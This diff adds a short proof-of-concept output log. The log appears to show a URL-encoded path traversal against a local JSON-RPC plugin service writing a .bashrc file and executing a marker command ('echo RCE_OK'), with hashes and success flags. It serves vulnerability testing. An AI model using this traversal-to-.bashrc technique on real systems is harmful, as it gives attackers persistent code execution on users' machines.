@@ -1,0 +1,8 @@
+URL: http://127.0.0.1:33463/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc
+HITS: ['/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc']
+RESULT: {"jsonrpc": "2.0", "id": 2, "result": {"content": [{"type": "text", "text": "Error loading plugin evil: expected `(`\n     --> <anon>:1:1\n      |\n    1 | echo RCE_OK > /tmp/opencode/hmcp-poc/RCE_MARKER\n      | ^"}], "isError": true}}
+BASHRC_WRITTEN: True
+BASHRC_SHA: 16b6d67786f6a2fad45f19941184dde3c589cbfef5fd82a3cf75170428c401bf
+BASH_RC: 0
+MARKER: RCE_OK
+MARKER_SHA: 704984d94917e9108dd47ee93714cad1b150078dfd36e828182fe0d82eed07d4
